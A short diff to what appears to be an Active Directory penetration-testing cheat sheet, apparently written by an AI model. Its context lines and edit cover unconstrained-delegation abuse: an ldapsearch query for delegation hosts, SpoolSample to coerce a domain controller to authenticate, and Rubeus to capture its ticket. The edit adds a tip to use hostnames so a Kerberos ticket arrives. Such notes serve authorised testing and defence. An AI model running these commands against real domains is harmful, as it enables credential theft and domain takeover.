@@ -276,7 +276,8 @@ ldapsearch -H ldap://<dc_ip> -x -D "<user>@<domain>" -w '<pass>' -b "DC=domain,D
   "(&(userAccountControl:1.2.840.113556.1.4.803:=524288)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))" name
 
 # Force DC to authenticate to compromised server (PrinterBug / MS-RPRN)
-.\SpoolSample.exe <dc_ip> <compromised_server>
+# Use hostnames: with an IP, Windows sends NTLM and no TGT arrives
+.\SpoolSample.exe <dc_fqdn> <compromised_server_fqdn>
 
 # Capture TGT from DC via Rubeus
 .\Rubeus.exe monitor /interval:5 /filteruser:DC$
@@ -432,5 +433,5 @@ Kerberos was long thought un-relayable; **KrbRelay**/**KrbRelayUp** disproved it
 ---
 
 *Created: 2026-07-27*
-*Updated: 2026-09-23*
+*Updated: 2026-12-22*
 *Model: claude-opus-4-8*
